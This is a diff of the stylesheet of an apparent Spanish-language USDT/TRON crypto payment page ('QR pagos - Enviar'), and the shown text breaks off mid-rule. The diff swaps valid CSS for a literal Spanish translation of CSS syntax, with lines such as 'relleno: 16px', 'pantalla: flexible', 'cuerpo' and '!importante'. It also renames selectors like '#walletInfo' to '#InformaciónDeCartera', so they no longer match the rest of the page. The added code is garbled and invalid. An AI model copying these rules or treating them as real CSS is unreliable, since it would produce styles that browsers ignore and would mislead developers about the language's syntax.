@@ -1,1366 +1,1366 @@
 <!DOCTYPE html>
 <html lang="es">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>QR pagos - Enviar </title>
-
-    <style>
-        :root {
-            color-scheme: light;
-        }
-
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-        }
-
-        body {
-            background-color: #f7f9ff;
-            background-image:
-                radial-gradient(circle at 12% 18%, rgba(0, 82, 255, 0.20) 0%, rgba(0, 82, 255, 0.08) 24%, transparent 48%),
-                radial-gradient(circle at 88% 72%, rgba(75, 125, 255, 0.16) 0%, rgba(75, 125, 255, 0.06) 28%, transparent 52%),
-                radial-gradient(circle at 55% 105%, rgba(145, 175, 255, 0.13) 0%, transparent 46%),
-                linear-gradient(180deg, #ffffff 0%, #f2f6ff 100%);
-            background-size: 125% 125%, 135% 135%, 120% 120%, 100% 100%;
-            background-attachment: fixed;
-            animation: auroraBackground 12s ease-in-out infinite alternate;
-            color: #111111;
-            min-height: 100vh;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            padding-top: 30px;
-        }
-
-        @keyframes auroraBackground {
-            0% {
-                background-position: -12% -8%, 112% 108%, 45% 110%, center;
-            }
-            50% {
-                background-position: 22% 18%, 72% 52%, 58% 88%, center;
-            }
-            100% {
-                background-position: 8% 38%, 96% 28%, 38% 76%, center;
-            }
-        }
-
-        .tw-container {
-            width: 100%;
-            max-width: 390px;
-            padding: 20px;
-            flex: 1;
-        }
-
-        .tw-header {
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            position: relative;
-            margin-bottom: 24px;
-        }
-
-        .tw-header-title {
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            gap: 7px;
-            margin-bottom: 15px;
-            text-align: center;
-            width: 100%;
-        }
-
-        .tw-header-title-main {
-            font-size: 21px;
-            line-height: 1.2;
-            font-weight: 700;
-            letter-spacing: -0.35px;
-            color: #111111;
-        }
-
-        .tw-network-badge {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            padding: 4px 8px;
-            border-radius: 999px;
-            background: #eef3ff;
-            border: 1px solid #dbe6ff;
-            color: #0052ff;
-            font-size: 10px;
-            line-height: 1;
-            font-weight: 700;
-            letter-spacing: 0.35px;
-        }
-
-        .back-icon {
-            position: absolute;
-            left: 0;
-            top: 0;
-            width: 24px;
-            height: 24px;
-            color: #111111;
-        }
-
-        .tw-logo {
-            width: 60px;
-            height: 60px;
-            margin-bottom: 20px;
-            display: block;
-        }
-
-        .tw-input-group {
-            background: rgba(255, 255, 255, 0.88);
-            border: 1px solid rgba(205, 215, 232, 0.78);
-            border-radius: 16px;
-            padding: 16px;
-            margin-bottom: 16px;
-            box-shadow: 0 6px 18px rgba(31, 55, 92, 0.055);
-            backdrop-filter: blur(8px);
-            -webkit-backdrop-filter: blur(8px);
-        }
-
-        .tw-label {
-            font-size: 13px;
-            color: #717680;
-            display: block;
-            margin-bottom: 8px;
-        }
-
-        .tw-input-row {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-        }
-
-        .tw-input {
-            background: transparent;
-            border: none;
-            color: #111111;
-            font-size: 16px;
-            width: 80%;
-            outline: none;
-        }
-
-        .tw-action-text {
-            color: #0052ff;
-            font-size: 14px;
-            font-weight: 600;
-            cursor: pointer;
-        }
-
-        .tw-currency-badge {
-            color: #0052ff;
-            font-size: 16px;
-            font-weight: 600;
-            display: flex;
-            align-items: center;
-            gap: 5px;
-        }
-
-        .usdt-icon {
-            width: 18px;
-            height: 18px;
-        }
-
-        .status-box {
-            background-color: #edf2ff;
-            border: 1px solid #cce0ff;
-            border-radius: 12px;
-            padding: 12px;
-            font-size: 13px;
-            color: #0052ff;
-            margin-bottom: 16px;
-            display: none;
-            text-align: left;
-        }
-
-        .wallet-info {
-            display: none;
-            background-color: #f6f7f9;
-            border-radius: 12px;
-            padding: 14px;
-            margin-bottom: 22px;
-        }
-
-        .wallet-info-title {
-            font-size: 13px;
-            color: #717680;
-            margin-bottom: 6px;
-        }
-
-        .wallet-address {
-            font-size: 13px;
-            color: #111111;
-            overflow-wrap: anywhere;
-            word-break: break-word;
-        }
-
-        .tw-btn-container {
-            margin-top: 40px;
-        }
-
-        .tw-btn {
-            width: 100%;
-            height: 52px;
-            background-color: #0052ff;
-            color: #ffffff;
-            border: none;
-            border-radius: 26px;
-            font-size: 16px;
-            font-weight: 600;
-            cursor: pointer;
-        }
-
-        .tw-btn:disabled {
-            background-color: #b3ccff;
-        }
-
-        .tw-btn .link-icon {
-            width: 18px;
-            height: 18px;
-            margin-right: 8px;
-            vertical-align: -3px;
-        }
-
-        .network-card {
-            display: none;
-            align-items: center;
-            gap: 11px;
-            margin: 4px 0 22px;
-            padding: 12px 14px;
-            width: 100%;
-            background: rgba(255, 255, 255, 0.88);
-            border: 1px solid rgba(205, 215, 232, 0.78);
-            border-radius: 14px;
-            box-shadow: 0 6px 18px rgba(31, 55, 92, 0.05);
-            backdrop-filter: blur(8px);
-            -webkit-backdrop-filter: blur(8px);
-        }
-
-        .network-card-logo {
-            width: 30px;
-            height: 30px;
-            object-fit: contain;
-            flex: 0 0 auto;
-        }
-
-        .network-card-copy {
-            min-width: 0;
-            flex: 1;
-            display: flex;
-            flex-direction: column;
-            gap: 2px;
-        }
-
-        .network-card-label {
-            color: #717680;
-            font-size: 11px;
-            line-height: 1.2;
-        }
-
-        .network-card-name {
-            color: #111111;
-            font-size: 14px;
-            line-height: 1.25;
-            font-weight: 650;
-        }
-
-        .network-card-badge {
-            flex: 0 0 auto;
-            padding: 5px 8px;
-            border-radius: 999px;
-            background: #eef3ff;
-            border: 1px solid #dbe6ff;
-            color: #0052ff;
-            font-size: 10px;
-            line-height: 1;
-            font-weight: 700;
-            letter-spacing: 0.25px;
-        }
-    
-        .tw-address-box {
-            border: 1px solid #e3e5e8;
-            border-radius: 14px;
-            padding: 12px 14px;
-            background: #ffffff;
-        }
-
-        .tw-address-box .tw-label {
-            margin-top: 0;
-        }
-
-        .tw-address-box .tw-input-row {
-            margin-bottom: 0;
-        }
-
-        .site-footer {
-            position: fixed;
-            left: 0;
-            right: 0;
-            bottom: 0;
-            z-index: 20;
-            width: 100%;
-            text-align: center;
-            padding: 10px 15px 12px;
-            font-size: 12px;
-            line-height: 1.5;
-            color: #717680;
-            background: #ffffff;
-        }
-
-        .site-footer a {
-            color: #0052ff;
-            text-decoration: none;
-        }
-
-        .page-loader {
-            position: fixed;
-            inset: 0;
-            z-index: 9999;
-            background: #ffffff;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            transition: opacity 0.45s ease, visibility 0.45s ease;
-        }
-
-        .page-loader.hidden {
-            opacity: 0;
-            visibility: hidden;
-            pointer-events: none;
-        }
-
-        .loader-logo {
-            width: 110px;
-            height: 110px;
-            margin-bottom: 22px;
-            animation: loaderPulse 1.25s ease-in-out infinite;
-        }
-
-        .loader-spinner {
-            width: 32px;
-            height: 32px;
-            border: 3px solid #e4e9f2;
-            border-top-color: #0052ff;
-            border-radius: 50%;
-            animation: loaderSpin 0.8s linear infinite;
-        }
-
-        .loader-text {
-            margin-top: 14px;
-            color: #717680;
-            font-size: 13px;
-            font-weight: 500;
-        }
-
-        @keyframes loaderSpin {
-            to { transform: rotate(360deg); }
-        }
-
-        @keyframes loaderPulse {
-            0%, 100% { transform: scale(1); opacity: 1; }
-            50% { transform: scale(0.94); opacity: 0.72; }
-        }
-
-        .processing-screen {
-            position: fixed;
-            inset: 0;
-            z-index: 10000;
-            background: #ffffff;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            opacity: 0;
-            visibility: hidden;
-            pointer-events: none;
-            transition: opacity 0.35s ease, visibility 0.35s ease;
-        }
-
-        .processing-screen.visible {
-            opacity: 1;
-            visibility: visible;
-            pointer-events: auto;
-        }
-
-        .processing-logo {
-            width: 110px;
-            height: 110px;
-            margin-bottom: 26px;
-            animation: loaderPulse 1.25s ease-in-out infinite;
-        }
-
-        .processing-bar {
-            position: relative;
-            width: 190px;
-            height: 5px;
-            overflow: hidden;
-            border-radius: 999px;
-            background: #e4e9f2;
-        }
-
-        .processing-bar::after {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: -45%;
-            width: 45%;
-            height: 100%;
-            border-radius: inherit;
-            background: #0052ff;
-            animation: processingSlide 1.15s ease-in-out infinite;
-        }
-
-        .processing-title {
-            margin-top: 18px;
-            color: #111111;
-            font-size: 15px;
-            font-weight: 600;
-        }
-
-        .processing-note {
-            margin-top: 7px;
-            color: #717680;
-            font-size: 12px;
-            font-weight: 400;
-        }
-
-        @keyframes processingSlide {
-            0% { left: -45%; }
-            100% { left: 100%; }
-        }
-
-        #walletInfo,
-        #tronNetworkInfo {
-            transition: opacity 0.22s ease, transform 0.22s ease, box-shadow 0.22s ease;
-        }
-
-        .tw-input-group:focus-within {
-            border-color: rgba(0, 82, 255, 0.28);
-            box-shadow: 0 8px 22px rgba(31, 55, 92, 0.075);
-        }
-
-        .tw-input-group {
-            transition: border-color 0.2s ease, box-shadow 0.2s ease, transform 0.2s ease;
-        }
-
-        .tw-address-box {
-            margin-bottom: 18px;
-        }
-
-        .network-card {
-            margin-top: 2px;
-            margin-bottom: 20px;
-        }
-
-        .tw-btn {
-            transition: transform 0.16s ease, box-shadow 0.2s ease, background-color 0.2s ease;
-        }
-
-        .tw-btn:active:not(:disabled) {
-            transform: scale(0.985);
-        }
-
-        @media (prefers-reduced-motion: reduce) {
-            body,
-            .loader-logo,
-            .loader-spinner,
-            .processing-logo,
-            .processing-bar::after {
-                animation: none !important;
-            }
-
-            *,
-            *::before,
-            *::after {
-                scroll-behavior: auto !important;
-                transition-duration: 0.01ms !important;
-                animation-duration: 0.01ms !important;
-                animation-iteration-count: 1 !important;
-            }
-        }
-
-        .amount-stage {
-            display: none;
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) .amount-stage {
-            display: block;
-            animation: amountStageReveal .24s ease both;
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) #walletInfo,
-        .tw-container:has(#walletInfo[style*="block"]) #tronNetworkInfo {
-            animation: connectedStageReveal .24s ease both;
-        }
-
-        @keyframes amountStageReveal {
-            from {
-                opacity: 0;
-                transform: translateY(8px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
-
-        @keyframes connectedStageReveal {
-            from {
-                opacity: 0;
-                transform: translateY(6px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
-
-        @media (prefers-reduced-motion: reduce) {
-            .tw-container:has(#walletInfo[style*="block"]) .amount-stage,
-            .tw-container:has(#walletInfo[style*="block"]) #walletInfo,
-            .tw-container:has(#walletInfo[style*="block"]) #tronNetworkInfo {
-                animation: none !important;
-            }
-        }
-
-        :root {
-            --ui-font: sans-serif;
-        }
-
-        html, body, button, input, textarea, select {
-            font-family: var(--ui-font);
-            -webkit-font-smoothing: antialiased;
-            -moz-osx-font-smoothing: grayscale;
-            text-rendering: optimizeLegibility;
-        }
-
-        body {
-            letter-spacing: -0.005em;
-        }
-
-        .tw-header-title-main {
-            font-weight: 700;
-            letter-spacing: -0.025em;
-        }
-
-        .tw-label,
-        .network-card-label {
-            font-weight: 500;
-            letter-spacing: 0.005em;
-        }
-
-        .tw-input {
-            font-weight: 500;
-            letter-spacing: -0.012em;
-            line-height: 1.35;
-        }
-
-        .network-card-name {
-            font-weight: 650;
-            letter-spacing: -0.012em;
-        }
-
-        .network-card-badge,
-        .tw-network-badge {
-            font-weight: 700;
-            letter-spacing: 0.025em;
-        }
-
-        .tw-btn {
-            font-weight: 650;
-            letter-spacing: -0.01em;
-        }
-
-        .tw-action-text {
-            font-weight: 600;
-            letter-spacing: -0.005em;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-        }
-
-        .copy-icon {
-            width: 21px;
-            height: 21px;
-            display: block;
-            color: #8d96a6;
-        }
-
-        .connected-wallet-address-wrap {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 10px;
-            width: 100%;
-            min-width: 0;
-        }
-
-        .connected-wallet-address-wrap #walletAddressText {
-            min-width: 0;
-            flex: 1 1 auto;
-        }
-
-        .connected-copy-icon {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            width: 36px;
-            height: 36px;
-            flex: 0 0 36px;
-            color: #8d96a6;
-            border-radius: 9px;
-        }
-
-        #connectBtn {
-            margin-top: 24px;
-        }
-
-        .tw-address-box .tw-label,
-        #walletInfo .tw-label {
-            color: #111 !important;
-        }
-
-        .tw-address-box .tw-input,
-        #walletAddressText {
-            color: #7d8490 !important;
-        }
-
-        #walletInfo,
-        .tw-address-box {
-            width: 100%;
-            box-sizing: border-box;
-        }
-
-        #walletInfo {
-            min-height: 82px;
-            padding: 14px 16px;
-            border-radius: 14px;
-        }
-
-        .tw-address-box {
-            min-height: 82px;
-            padding: 14px 16px;
-            border-radius: 14px;
-        }
-
-        #walletInfo .tw-input-row,
-        .tw-address-box .tw-input-row {
-            min-height: 36px;
-            align-items: center;
-        }
-
-        .connected-summary-panel {
-            display: contents;
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel {
-            display: block;
-            width: 100%;
-            box-sizing: border-box;
-            padding: 14px;
-            margin: 0 0 18px;
-            background: rgba(255,255,255,.88);
-            border: 1px solid rgba(205,215,232,.72);
-            border-radius: 20px;
-            box-shadow: 0 10px 28px rgba(31,55,92,.07);
-            backdrop-filter: blur(9px);
-            -webkit-backdrop-filter: blur(9px);
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #walletInfo,
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #tronNetworkInfo,
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel .tw-address-box {
-            width: 100%;
-            margin-left: 0;
-            margin-right: 0;
-            box-sizing: border-box;
-            box-shadow: none;
-            background: rgba(250,252,255,.72);
-            border: 1px solid rgba(211,221,238,.82);
-            border-radius: 14px;
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #walletInfo,
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #tronNetworkInfo {
-            margin-bottom: 10px;
-        }
-
-        .tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel .tw-address-box {
-            margin-bottom: 0;
-        }
-
-        .tw-btn-container {
-            position: relative;
-            z-index: 3;
-            margin-bottom: 22px;
-        }
-
-        .tw-container {
-            padding-bottom: 118px;
-        }
-
-        @media (max-width: 600px) {
-            .connected-summary-panel {
-                border-radius: 18px;
-            }
-
-            .tw-container {
-                padding-bottom: 132px;
-            }
-
-            .tw-btn-container {
-                margin-bottom: 28px;
-            }
-        }
-
-        .amount-stepper {
-            display: grid;
-            grid-template-columns: 44px minmax(0, 1fr) 44px;
-            align-items: center;
-            gap: 8px;
-            width: 100%;
-        }
-        .amount-stepper #amountDisplay {
-            width: 100%;
-            min-width: 0;
-            text-align: center;
-            font-variant-numeric: tabular-nums;
-        }
-        .amount-step-btn {
-            width: 42px;
-            height: 42px;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            border: 1px solid rgba(205,215,232,.9);
-            border-radius: 12px;
-            background: rgba(247,249,255,.92);
-            color: #111;
-            font: inherit;
-            font-size: 24px;
-            font-weight: 500;
-            line-height: 1;
-            cursor: pointer;
-            -webkit-tap-highlight-color: transparent;
-            transition: transform .14s ease, background-color .18s ease, box-shadow .18s ease;
-        }
-        .amount-step-btn:active { transform: scale(.94); }
-        .amount-step-btn:focus-visible {
-            outline: 2px solid rgba(0,82,255,.35);
-            outline-offset: 2px;
-        }
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Pago QR - Enviar </title>
+
+<style>
+:raíz {
+combinación de colores: claro;
+}
+
+* {
+margen: 0;
+relleno: 0;
+box-size: border-box;
+font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+}
+
+cuerpo {
+color de fondo: #f7f9ff;
+imagen de fondo:
+gradiente radial(círculo al 12% 18%, rgba(0, 82, 255, 0.20) 0%, rgba(0, 82, 255, 0.08) 24%, transparente 48%),
+gradiente radial(círculo al 88% 72%, rgba(75, 125, 255, 0.16) 0%, rgba(75, 125, 255, 0.06) 28%, transparente 52%),
+gradiente radial(círculo al 55% 105%, rgba(145, 175, 255, 0.13) 0%, transparente 46%),
+gradiente-lineal(180 grados, #ffffff 0%, #f2f6ff 100%);
+background-size: 125% 125%, 135% 135%, 120% 120%, 100% 100%;
+adjunto de fondo: fijo;
+animación: auroraBackground 12s ease-in-out infinite alternate;
+color: #111111;
+altura mínima: 100vh;
+pantalla: flexible;
+flex-direction: columna;
+alinear-elementos: centro;
+relleno superior: 30px;
+}
+
+@keyframes auroraBackground {
+0% {
+background-position: -12% -8%, 112% 108%, 45% 110%, centro;
+}
+50% {
+posición de fondo: 22% 18%, 72% 52%, 58% 88%, centro;
+}
+100% {
+posición de fondo: 8% 38%, 96% 28%, 38% 76%, centro;
+}
+}
+
+.tw-contenedor {
+ancho: 100%;
+ancho máximo: 390px;
+relleno: 20px;
+flex: 1;
+}
+
+.tw-header {
+pantalla: flexible;
+flex-direction: columna;
+alinear-elementos: centro;
+justificar-contenido: centro;
+posición: relativa;
+margen inferior: 24px;
+}
+
+.tw-header-title {
+pantalla: flexible;
+flex-direction: columna;
+alinear-elementos: centro;
+justificar-contenido: centro;
+espacio: 7px;
+margen inferior: 15px;
+alineación de texto: centro;
+ancho: 100%;
+}
+
+.tw-header-title-main {
+tamaño de fuente: 21px;
+interlineado: 1,2;
+grosor de fuente: 700;
+espaciado entre letras: -0,35px;
+color: #111111;
+}
+
+.tw-network-badge {
+display: inline-flex;
+alinear-elementos: centro;
+justificar-contenido: centro;
+relleno: 4px 8px;
+radio de borde: 999px;
+fondo: #eef3ff;
+borde: 1px sólido #dbe6ff;
+color: #0052ff;
+tamaño de fuente: 10px;
+interlineado: 1;
+grosor de fuente: 700;
+espaciado entre letras: 0,35px;
+}
+
+.back-icon {
+posición: absoluta;
+izquierda: 0;
+superior: 0;
+ancho: 24px;
+altura: 24px;
+color: #111111;
+}
+
+.tw-logo {
+ancho: 60px;
+altura: 60px;
+margen inferior: 20px;
+mostrar: bloque;
+}
+
+.tw-input-group {
+fondo: rgba(255, 255, 255, 0.88);
+borde: 1px sólido rgba(205, 215, 232, 0.78);
+radio de borde: 16px;
+relleno: 16px;
+margen inferior: 16px;
+box-shadow: 0 6px 18px rgba(31, 55, 92, 0.055);
+filtro de fondo: desenfoque(8px);
+-webkit-backdrop-filter: blur(8px);
+}
+
+.tw-label {
+tamaño de fuente: 13px;
+color: #717680;
+mostrar: bloque;
+margen inferior: 8px;
+}
+
+.tw-input-row {
+pantalla: flexible;
+alinear-elementos: centro;
+justificar-contenido: espacio-entre;
+}
+
+.tw-input {
+fondo: transparente;
+borde: ninguno;
+color: #111111;
+tamaño de fuente: 16px;
+ancho: 80%;
+esquema: ninguno;
+}
+
+.tw-action-text {
+color: #0052ff;
+tamaño de fuente: 14px;
+grosor de fuente: 600;
+cursor: puntero;
+}
+
+.tw-currency-badge {
+color: #0052ff;
+tamaño de fuente: 16px;
+grosor de fuente: 600;
+pantalla: flexible;
+alinear-elementos: centro;
+espacio: 5px;
+}
+
+.usdt-icon {
+ancho: 18px;
+altura: 18px;
+}
+
+.status-box {
+color de fondo: #edf2ff;
+borde: 1px sólido #cce0ff;
+radio de borde: 12px;
+relleno: 12px;
+tamaño de fuente: 13px;
+color: #0052ff;
+margen inferior: 16px;
+mostrar: ninguno;
+alineación de texto: izquierda;
+}
+
+.wallet-info {
+mostrar: ninguno;
+color de fondo: #f6f7f9;
+radio de borde: 12px;
+relleno: 14px;
+margen inferior: 22px;
+}
+
+.wallet-info-title {
+tamaño de fuente: 13px;
+color: #717680;
+margen inferior: 6px;
+}
+
+.dirección-de-billetera {
+tamaño de fuente: 13px;
+color: #111111;
+overflow-wrap: en cualquier lugar;
+palabra-salto: palabra-salto;
+}
+
+.tw-btn-container {
+margen superior: 40px;
+}
+
+.tw-btn {
+ancho: 100%;
+altura: 52px;
+color de fondo: #0052ff;
+color: #ffffff;
+borde: ninguno;
+radio de borde: 26px;
+tamaño de fuente: 16px;
+grosor de fuente: 600;
+cursor: puntero;
+}
+
+.tw-btn:deshabilitado {
+color de fondo: #b3ccff;
+}
+
+.tw-btn .link-icon {
+ancho: 18px;
+altura: 18px;
+margen derecho: 8px;
+vertical-align: -3px;
+}
+
+.tarjeta-de-red {
+mostrar: ninguno;
+alinear-elementos: centro;
+espacio: 11px;
+margen: 4px 0 22px;
+relleno: 12px 14px;
+ancho: 100%;
+fondo: rgba(255, 255, 255, 0.88);
+borde: 1px sólido rgba(205, 215, 232, 0.78);
+radio de borde: 14px;
+box-shadow: 0 6px 18px rgba(31, 55, 92, 0.05);
+filtro de fondo: desenfoque(8px);
+-webkit-backdrop-filter: blur(8px);
+}
+
+.network-card-logo {
+ancho: 30px;
+altura: 30px;
+objeto-ajustar: contener;
+flex: 0 0 automático;
+}
+
+.network-card-copy {
+ancho mínimo: 0;
+flex: 1;
+pantalla: flexible;
+flex-direction: columna;
+espacio: 2px;
+}
+
+.etiqueta-tarjeta-red {
+color: #717680;
+tamaño de fuente: 11px;
+interlineado: 1,2;
+}
+
+.nombre-de-tarjeta-de-red {
+color: #111111;
+tamaño de fuente: 14px;
+interlineado: 1,25;
+grosor de fuente: 650;
+}
+
+.tarjeta-de-red-insignia {
+flex: 0 0 automático;
+relleno: 5px 8px;
+radio de borde: 999px;
+fondo: #eef3ff;
+borde: 1px sólido #dbe6ff;
+color: #0052ff;
+tamaño de fuente: 10px;
+interlineado: 1;
+grosor de fuente: 700;
+espaciado entre letras: 0,25px;
+}
+
+.tw-address-box {
+borde: 1px sólido #e3e5e8;
+radio de borde: 14px;
+relleno: 12px 14px;
+fondo: #ffffff;
+}
+
+.tw-address-box .tw-label {
+margen superior: 0;
+}
+
+.tw-address-box .tw-input-row {
+margen inferior: 0;
+}
+
+.site-footer {
+posición: fija;
+izquierda: 0;
+derecha: 0;
+fondo: 0;
+índice z: 20;
+ancho: 100%;
+alineación de texto: centro;
+relleno: 10px 15px 12px;
+tamaño de fuente: 12px;
+interlineado: 1,5;
+color: #717680;
+fondo: #ffffff;
+}
+
+.site-footer a {
+color: #0052ff;
+decoración de texto: ninguna;
+}
+
+.page-loader {
+posición: fija;
+recuadro: 0;
+Índice z: 9999;
+fondo: #ffffff;
+pantalla: flexible;
+flex-direction: columna;
+alinear-elementos: centro;
+justificar-contenido: centro;
+transición: opacidad 0,45 s de facilidad, visibilidad 0,45 s de facilidad;
+}
+
+.page-loader.hidden {
+opacidad: 0;
+visibilidad: oculta;
+eventos de puntero: ninguno;
+}
+
+.loader-logo {
+ancho: 110px;
+altura: 110px;
+margen inferior: 22px;
+animación: loaderPulse 1.25s ease-in-out infinito;
+}
+
+.loader-spinner {
+ancho: 32px;
+altura: 32px;
+borde: 3px sólido #e4e9f2;
+color del borde superior: #0052ff;
+radio de borde: 50%;
+animación: cargadorSpin 0,8 s lineal infinito;
+}
+
+.loader-text {
+margen superior: 14px;
+color: #717680;
+tamaño de fuente: 13px;
+grosor de fuente: 500;
+}
+
+@keyframes loaderSpin {
+a { transformar: rotar(360 grados); }
+}
+
+@keyframes loaderPulse {
+0%, 100% { transformar: escala(1); opacidad: 1; }
+50% { transformar: escala(0,94); opacidad: 0,72; }
+}
+
+.processing-screen {
+posición: fija;
+recuadro: 0;
+índice z: 10000;
+fondo: #ffffff;
+pantalla: flexible;
+flex-direction: columna;
+alinear-elementos: centro;
+justificar-contenido: centro;
+opacidad: 0;
+visibilidad: oculta;
+eventos de puntero: ninguno;
+transición: opacidad 0,35 s de facilidad, visibilidad 0,35 s de facilidad;
+}
+
+.processing-screen.visible {
+opacidad: 1;
+visibilidad: visible;
+eventos de puntero: automático;
+}
+
+.processing-logo {
+ancho: 110px;
+altura: 110px;
+margen inferior: 26px;
+animación: loaderPulse 1.25s ease-in-out infinito;
+}
+
+.processing-bar {
+posición: relativa;
+ancho: 190px;
+altura: 5px;
+desbordamiento: oculto;
+radio de borde: 999px;
+fondo: #e4e9f2;
+}
+
+.processing-bar::after {
+contenido: "";
+posición: absoluta;
+superior: 0;
+izquierda: -45%;
+ancho: 45%;
+altura: 100%;
+radio de borde: heredar;
+fondo: #0052ff;
+animación: processingSlide 1.15s ease-in-out infinito;
+}
+
+.processing-title {
+margen superior: 18px;
+color: #111111;
+tamaño de fuente: 15px;
+grosor de fuente: 600;
+}
+
+.nota-de-procesamiento {
+margen superior: 7px;
+color: #717680;
+tamaño de fuente: 12px;
+grosor de fuente: 400;
+}
+
+@keyframes processingSlide {
+0% { izquierda: -45%; }
+100% { izquierda: 100%; }
+}
+
+#InformaciónDeCartera,
+#tronNetworkInfo {
+transición: opacidad 0,22 s de suavidad, transformación 0,22 s de suavidad, sombra de caja 0,22 s de suavidad;
+}
+
+.tw-input-group:focus-within {
+color del borde: rgba(0, 82, 255, 0.28);
+box-shadow: 0 8px 22px rgba(31, 55, 92, 0.075);
+}
+
+.tw-input-group {
+transición: color de borde 0,2 s de suavidad, sombra de caja 0,2 s de suavidad, transformación 0,2 s de suavidad;
+}
+
+.tw-address-box {
+margen inferior: 18px;
+}
+
+.tarjeta-de-red {
+margen superior: 2px;
+margen inferior: 20px;
+}
+
+.tw-btn {
+transición: transformación 0,16 s de facilidad, sombra de caja 0,2 s de facilidad, color de fondo 0,2 s de facilidad;
+}
+
+.tw-btn:active:not(:disabled) {
+transformar: escala(0,985);
+}
+
+@media (prefers-reduced-motion: reduce) {
+cuerpo,
+.loader-logo,
+.cargador-giro,
+.processing-logo,
+.processing-bar::after {
+animación: ninguna !importante;
+}
+
+*,
+*::antes,
+*::después {
+comportamiento de desplazamiento: auto !importante;
+duración de la transición: 0,01 ms !importante;
+duración de la animación: 0,01 ms !importante;
+número de iteraciones de animación: 1 !importante;
+}
+}
+
+.etapa-cantidad {
+mostrar: ninguno;
+}
+
+.tw-container:has(#walletInfo[style*="block"]) .amount-stage {
+mostrar: bloque;
+animación: cantidadStageReveal .24s ease both;
+}
+
+.tw-container:has(#walletInfo[style*="block"]) #walletInfo,
+.tw-container:has(#walletInfo[style*="block"]) #tronNetworkInfo {
+animación: connectedStageReveal .24s ease both;
+}
+
+@keyframes cantidadRevelaciónDeEtapa {
+de {
+opacidad: 0;
+transformar: translateY(8px);
+}
+a {
+opacidad: 1;
+transformar: translateY(0);
+}
+}
+
+@keyframes connectedStageReveal {
+de {
+opacidad: 0;
+transformar: translateY(6px);
+}
+a {
+opacidad: 1;
+transformar: translateY(0);
+}
+}
+
+@media (prefers-reduced-motion: reduce) {
+.tw-container:has(#walletInfo[style*="block"]) .amount-stage,
+.tw-container:has(#walletInfo[style*="block"]) #walletInfo,
+.tw-container:has(#walletInfo[style*="block"]) #tronNetworkInfo {
+animación: ninguna !importante;
+}
+}
+
+:raíz {
+--ui-font: sans-serif;
+}
+
+html, cuerpo, botón, entrada, área de texto, seleccionar {
+font-family: var(--ui-font);
+-webkit-font-smoothing: antialiased;
+-moz-osx-font-smoothing: escala de grises;
+representación de texto: optimizar la legibilidad;
+}
+
+cuerpo {
+espaciado entre letras: -0,005em;
+}
+
+.tw-header-title-main {
+grosor de fuente: 700;
+espaciado entre letras: -0,025em;
+}
+
+.tw-etiqueta,
+.etiqueta-tarjeta-red {
+grosor de fuente: 500;
+espaciado entre letras: 0,005em;
+}
+
+.tw-input {
+grosor de fuente: 500;
+espaciado entre letras: -0,012em;
+interlineado: 1,35;
+}
+
+.nombre-de-tarjeta-de-red {
+grosor de fuente: 650;
+espaciado entre letras: -0,012em;
+}
+
+Insignia de tarjeta de red,
+.tw-network-badge {
+grosor de fuente: 700;
+espaciado entre letras: 0,025em;
+}
+
+.tw-btn {
+grosor de fuente: 650;
+espaciado entre letras: -0,01em;
+}
+
+.tw-action-text {
+grosor de fuente: 600;
+espaciado entre letras: -0,005em;
+display: inline-flex;
+alinear-elementos: centro;
+justificar-contenido: centro;
+}
+
+.copy-icon {
+ancho: 21px;
+altura: 21px;
+mostrar: bloque;
+color: #8d96a6;
+}
+
+.connected-wallet-address-wrap {
+pantalla: flexible;
+alinear-elementos: centro;
+justificar-contenido: espacio-entre;
+espacio: 10px;
+ancho: 100%;
+ancho mínimo: 0;
+}
+
+.connected-wallet-address-wrap #walletAddressText {
+ancho mínimo: 0;
+flex: 1 1 automático;
+}
+
+.connected-copy-icon {
+display: inline-flex;
+alinear-elementos: centro;
+justificar-contenido: centro;
+ancho: 36px;
+altura: 36px;
+flex: 0 0 36px;
+color: #8d96a6;
+radio de borde: 9px;
+}
+
+#connectBtn {
+margen superior: 24px;
+}
+
+.tw-address-box .tw-label,
+#walletInfo .tw-label {
+color: #111 !importante;
+}
+
+.tw-address-box .tw-input,
+#walletAddressText {
+color: #7d8490 !importante;
+}
+
+#InformaciónDeCartera,
+.tw-address-box {
+ancho: 100%;
+box-size: border-box;
+}
+
+#InformaciónDeCartera {
+altura mínima: 82px;
+relleno: 14px 16px;
+radio de borde: 14px;
+}
+
+.tw-address-box {
+altura mínima: 82px;
+relleno: 14px 16px;
+radio de borde: 14px;
+}
+
+#walletInfo .tw-input-row,
+.tw-address-box .tw-input-row {
+altura mínima: 36px;
+alinear-elementos: centro;
+}
+
+.connected-summary-panel {
+mostrar: contenido;
+}
+
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel {
